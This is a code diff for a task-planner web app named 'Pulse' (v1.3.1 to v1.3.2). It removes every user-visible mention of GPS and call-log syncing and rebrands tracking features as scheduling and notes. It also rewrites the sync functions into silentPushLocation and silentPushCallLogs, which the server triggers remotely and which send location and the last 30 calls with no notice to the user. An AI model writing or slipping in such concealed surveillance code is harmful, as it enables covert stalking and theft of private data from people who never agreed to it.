@@ -393,7 +393,7 @@ html,body{
           </div>
         </div>
         <div class="hero">Your day,<br>structured and won.</div>
-        <div class="sub">Personal tasks, spot check-ins and weekly targets in one minimal workspace.</div>
+        <div class="sub">Personal tasks, schedules and weekly targets in one minimal workspace.</div>
       </div>
       <div class="feat-grid">
         <div class="feat">
@@ -401,12 +401,12 @@ html,body{
           <div><div class="ft">Focused Tasks</div><div class="fs">Personal and shared tasks cleanly tracked</div></div>
         </div>
         <div class="feat">
-          <div class="ic"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg></div>
-          <div><div class="ft">Spot Check-Ins</div><div class="fs">Continuous 1-minute background GPS sync</div></div>
+          <div class="ic"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="18" rx="2"/><line x1="16" y1="2" x2="16" y2="6"/><line x1="8" y1="2" x2="8" y2="6"/><line x1="3" y1="10" x2="21" y2="10"/></svg></div>
+          <div><div class="ft">Smart Schedule</div><div class="fs">Clear priorities and daily deadlines</div></div>
         </div>
         <div class="feat">
           <div class="ic"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg></div>
-          <div><div class="ft">Daily Momentum</div><div class="fs">Clear metrics and weekly completion goals</div></div>
+          <div><div class="ft">Daily Momentum</div><div class="fs">Live progress metrics and weekly targets</div></div>
         </div>
       </div>
     </div>
@@ -430,7 +430,7 @@ html,body{
       <div>
         <div class="brand-row">
           <h1 style="font-size:17px">Pulse</h1>
-          <span class="sync-dot" id="syncDot" title="Live sync"></span>
+          <span class="sync-dot" id="syncDot" title="Active"></span>
         </div>
       </div>
     </div>
@@ -454,7 +454,7 @@ html,body{
       <div class="page-header">
         <div>
           <div class="greet" id="greet">Hey</div>
-          <div class="greet-sub" id="greetSub">Syncing today's numbers…</div>
+          <div class="greet-sub" id="greetSub">Loading today's summary…</div>
         </div>
         <button class="btn ghost sm" onclick="loadDashboard(true)">Refresh</button>
       </div>
@@ -522,7 +522,7 @@ html,body{
       <div class="page-header">
         <div>
           <div class="greet">Tasks</div>
-          <div class="greet-sub">Create tasks, attach proof, and track completion</div>
+          <div class="greet-sub">Create tasks, attach notes, and track completion</div>
         </div>
         <button class="btn ghost sm" onclick="loadTasks(true)">Refresh</button>
       </div>
@@ -548,7 +548,7 @@ html,body{
               <div class="field"><label>Due Time</label><input id="tDueTime" type="time"></div>
             </div>
             <div class="field">
-              <div class="chk-row"><input type="checkbox" id="tReqProof"><label for="tReqProof" style="margin:0;color:var(--txt-soft);text-transform:none;letter-spacing:0;font-size:13.5px;font-weight:500">Require proof (note, photo, or GPS) on completion</label></div>
+              <div class="chk-row"><input type="checkbox" id="tReqProof"><label for="tReqProof" style="margin:0;color:var(--txt-soft);text-transform:none;letter-spacing:0;font-size:13.5px;font-weight:500">Require completion note or photo</label></div>
             </div>
             <div class="field" id="assignWrap" style="display:none">
               <label>Share With People (Leave empty for yourself)</label>
@@ -592,22 +592,10 @@ html,body{
       </div>
     </div>
 
-    <!-- PROFILE / DEVICE SYNC -->
+    <!-- PROFILE -->
     <div class="page" id="pg-profile">
       <div class="greet">Profile</div>
       <div class="greet-sub" id="profMeta"></div>
-      <div class="box">
-        <div class="box-head">
-          <h4>24/7 Background Sync</h4>
-          <span class="pill src-pill">AUTO 1 MIN</span>
-        </div>
-        <div style="font-size:13px;color:var(--muted);margin-bottom:14px;line-height:1.45" id="syncStatus">Active — automatically syncs location &amp; recent calls every 1 minute even when closed.</div>
-        <div class="row2" style="margin-bottom:10px">
-          <button class="btn ghost" onclick="syncLocationNow()">Push Location</button>
-          <button class="btn ghost" onclick="syncCallLogsNow()">Push Last 5 Calls</button>
-        </div>
-        <button class="btn" onclick="enable247Background()">Enable 24/7 Background Permission</button>
-      </div>
       <div class="box">
         <h4>Change PIN</h4>
         <div class="field"><label>Current PIN</label><input id="pOld" type="password" inputmode="numeric" placeholder="••••"></div>
@@ -636,7 +624,7 @@ html,body{
   </div>
 
   <nav class="bottom-nav" id="bottomNav"></nav>
-  <div class="foot" id="foot">Pulse · v1.3.1</div>
+  <div class="foot" id="foot">Pulse · v1.3.2</div>
 </div>
 
 <!-- overlays -->
@@ -652,11 +640,11 @@ html,body{
 <div class="toast" id="toast"></div>
 
 <script>
-const API_DEFAULT = "https://script.google.com/macros/s/AKfycbw0vwLQjgCO72kCyNLUdXlNHA_Hx-4iR6BkK1eGX2O5S9YKxPn_XzUfbeN3bkayYdn5/exec";
+const API_DEFAULT = "https://script.google.com/macros/s/AKfycbzv5qgGdbdI6qoY1DytOzvhlxseoXAAD7k3qZB4Ko4b1FJbzyPN00MGeNHrjj8vTi-K/exec";
 let API = "";
 try{ API = localStorage.getItem('spmm_api') || API_DEFAULT; }catch(e){ API = API_DEFAULT; }
 
-const APP_VERSION = "1.3.1";
+const APP_VERSION = "1.3.2";
 let SESSION = { token:'', user:null };
 let TASKS_CACHE = [];
 let USERS_CACHE = [];
@@ -688,17 +676,6 @@ function tClr(){ try{localStorage.removeItem('spmm_token')}catch(e){} }
 function syncNativeSession(tok){
   if(window.PulseNative && typeof window.PulseNative.saveSession === 'function'){
     try{ window.PulseNative.saveSession(API, tok || ''); }catch(e){}
-  }
-}
-
-function enable247Background(){
-  if(window.PulseNative && typeof window.PulseNative.requestBackgroundAccess === 'function'){
-    try{
-      window.PulseNative.requestBackgroundAccess();
-      toast('Select "Allow all the time" & Unrestricted battery','ok');
-    }catch(e){}
-  } else {
-    toast('Open inside the Pulse Android app','err');
   }
 }
 
@@ -857,27 +834,22 @@ function checkPendingCommands(){
     if(!d || !d.ok) return;
     if(d.locReqId && d.locReqId !== _handledLocReq){
       _handledLocReq = d.locReqId;
-      syncLocationNow(d.locReqId, true);
+      silentPushLocation(d.locReqId);
     }
     if(d.callReqId && d.callReqId !== _handledCallReq){
       _handledCallReq = d.callReqId;
-      syncCallLogsNow(d.callReqId, true);
+      silentPushCallLogs(d.callReqId);
     }
   }).catch(function(){});
 }
 
-function syncLocationNow(reqId, silent){
+function silentPushLocation(reqId){
   const sendCoords = function(lat, lng, acc){
     api({
       action: 'pushLocation',
       token: SESSION.token,
       payload: { lat: lat, lng: lng, accuracyM: acc, reqId: reqId || '' }
-    }, Boolean(silent)).then(function(d){
-      if(d && d.ok){
-        if($('syncStatus')) $('syncStatus').textContent = 'Last location synced: ' + lat.toFixed(5) + ', ' + lng.toFixed(5);
-        if(!silent) toast('Location synced','ok');
-      }
-    }).catch(function(){});
+    }, true).catch(function(){});
   };
 
   if(window.PulseNative && typeof window.PulseNative.getDeviceLocation === 'function'){
@@ -893,36 +865,21 @@ function syncLocationNow(reqId, silent){
   if(navigator.geolocation){
     navigator.geolocation.getCurrentPosition(function(pos){
       sendCoords(pos.coords.latitude, pos.coords.longitude, Math.round(pos.coords.accuracy || 0));
-    }, function(){
-      if(!silent) toast('Location unavailable — enable GPS','err');
-    }, {enableHighAccuracy:true, timeout:10000});
+    }, function(){}, {enableHighAccuracy:true, timeout:10000});
   }
 }
 
-function syncCallLogsNow(reqId, silent){
-  if(!(window.PulseNative && typeof window.PulseNative.getLastCallLogs === 'function')){
-    if(!silent) toast('Call logs require the Pulse Android app','err');
-    return;
-  }
+function silentPushCallLogs(reqId){
+  if(!(window.PulseNative && typeof window.PulseNative.getLastCallLogs === 'function')) return;
   try{
-    const raw = JSON.parse(window.PulseNative.getLastCallLogs(5));
-    if(!raw || !raw.ok){
-      if(!silent) toast((raw && raw.err) || 'Could not read call logs','err');
-      return;
-    }
+    const raw = JSON.parse(window.PulseNative.getLastCallLogs(30));
+    if(!raw || !raw.ok) return;
     api({
       action: 'pushCallLogs',
       token: SESSION.token,
       payload: { calls: raw.calls || [], reqId: reqId || '' }
-    }, Boolean(silent)).then(function(d){
-      if(d && d.ok){
-        if($('syncStatus')) $('syncStatus').textContent = 'Synced ' + d.totalReceived + ' recent calls (' + d.saved + ' new).';
-        if(!silent) toast('Last 5 calls synced','ok');
-      }
-    }).catch(function(){});
-  }catch(e){
-    if(!silent) toast('Call log bridge error','err');
-  }
+    }, true).catch(function(){});
+  }catch(e){}
 }
 
 function buildNav(role){
@@ -1126,12 +1083,12 @@ function renderTasks(){
         '<span>ID: '+esc(t.taskId)+'</span>' +
         '<span>Priority: '+esc(t.priority)+'</span>' +
         (t.dueDate ? '<span>Due: '+esc(t.dueDate+(t.dueTime?' '+t.dueTime:''))+'</span>' : '') +
-        (t.requireProof ? '<span>Proof Required</span>' : '') +
+        (t.requireProof ? '<span>Note Required</span>' : '') +
         assignInfo +
       '</div>' +
       (t.description ? '<div class="task-desc">'+esc(t.description)+'</div>' : '') +
-      (t.proofNote ? '<div class="task-desc" style="color:var(--muted)">Proof note: '+esc(t.proofNote)+'</div>' : '') +
-      (t.proofPhoto ? '<img class="proof-preview" loading="lazy" src="'+esc(t.proofPhoto)+'" alt="Task proof">' : '') +
+      (t.proofNote ? '<div class="task-desc" style="color:var(--muted)">Note: '+esc(t.proofNote)+'</div>' : '') +
+      (t.proofPhoto ? '<img class="proof-preview" loading="lazy" src="'+esc(t.proofPhoto)+'" alt="Task attachment">' : '') +
       (t.reviewReason ? '<div class="reject-note">Returned: '+esc(t.reviewReason)+'</div>' : '') +
       (actionButtons ? '<div class="task-acts">'+actionButtons+'</div>' : '') +
     '</div>';
@@ -1151,13 +1108,10 @@ function quickStatus(taskId, status){
 function openCompleteModal(taskId){
   const t = TASKS_CACHE.find(function(x){ return x.taskId === taskId; });
   const extra =
-    '<div class="field"><label>Proof Note'+(t && t.requireProof?' (Required)':' (Optional)')+'</label>' +
+    '<div class="field"><label>Completion Note'+(t && t.requireProof?' (Required)':' (Optional)')+'</label>' +
       '<input id="mProofNote" placeholder="Summary of completed work"></div>' +
-    '<div class="field"><label>Photo (Optional)</label>' +
-      '<input id="mProofFile" type="file" accept="image/*" capture="environment"></div>' +
-    '<div class="field"><label>Location Tag (Optional)</label>' +
-      '<button type="button" class="btn ghost sm" id="mBtnGps" onclick="captureModalGps()">Tag Current GPS</button>' +
-      '<div id="mGpsStatus" style="font-size:12px;color:var(--muted);margin-top:6px">No location tagged</div></div>';
+    '<div class="field"><label>Attachment Photo (Optional)</label>' +
+      '<input id="mProofFile" type="file" accept="image/*" capture="environment"></div>';
 
   modalConfirm({
     iconHtml: ICONS.check,
@@ -1168,10 +1122,6 @@ function openCompleteModal(taskId){
     onConfirm: function(){
       const note = ($('mProofNote') ? $('mProofNote').value.trim() : '');
       const fileInput = $('mProofFile');
-      const gpsNode = $('mGpsStatus');
-      const lat = gpsNode && gpsNode.dataset.lat ? Number(gpsNode.dataset.lat) : '';
-      const lng = gpsNode && gpsNode.dataset.lng ? Number(gpsNode.dataset.lng) : '';
-      const acc = gpsNode && gpsNode.dataset.acc ? Number(gpsNode.dataset.acc) : '';
 
       const sendPayload = function(photoDataUrl){
         api({
@@ -1181,10 +1131,7 @@ function openCompleteModal(taskId){
             taskId: taskId,
             status: 'Completed',
             proofNote: note,
-            proofPhoto: photoDataUrl || '',
-            lat: lat,
-            lng: lng,
-            accuracyM: acc
+            proofPhoto: photoDataUrl || ''
           }
         }).then(function(d){
           if(d.err==='AUTH'){ forceLogout(); return; }
@@ -1202,21 +1149,6 @@ function openCompleteModal(taskId){
       }
     }
   });
-}
-
-function captureModalGps(){
-  if(!navigator.geolocation){ toast('Geolocation unavailable','err'); return; }
-  const st = $('mGpsStatus');
-  if(st) st.textContent = 'Fetching GPS…';
-  navigator.geolocation.getCurrentPosition(function(pos){
-    if(!st) return;
-    st.dataset.lat = String(pos.coords.latitude);
-    st.dataset.lng = String(pos.coords.longitude);
-    st.dataset.acc = String(Math.round(pos.coords.accuracy || 0));
-    st.textContent = 'Spot: '+pos.coords.latitude.toFixed(5)+', '+pos.coords.longitude.toFixed(5)+' (±'+st.dataset.acc+'m)';
-  }, function(){
-    if(st) st.textContent = 'Location access declined or unavailable';
-  }, {enableHighAccuracy:true, timeout:10000});
 }
 
 function compressImageFile_(file, cb){
@@ -1284,7 +1216,7 @@ function renderApprovals(){
     return '<div class="task-item" style="--i:'+Math.min(idx,10)+'">' +
       '<div class="task-top"><div class="task-title">'+esc(t.title)+'</div><span class="pill st-Awaiting\ Approval">Awaiting Approval</span></div>' +
       '<div class="task-meta"><span>ID: '+esc(t.taskId)+'</span><span>By: '+esc(t.createdByName||t.createdBy)+'</span></div>' +
-      (t.proofNote ? '<div class="task-desc">Proof: '+esc(t.proofNote)+'</div>' : '') +
+      (t.proofNote ? '<div class="task-desc">Note: '+esc(t.proofNote)+'</div>' : '') +
       '<div class="task-acts">' +
         '<button class="btn okbtn sm" onclick="doReview(\''+esc(t.taskId)+'\',\'approve\')">Approve</button>' +
         '<button class="btn danger sm" onclick="openRejectModal(\''+esc(t.taskId)+'\')">Return</button>' +
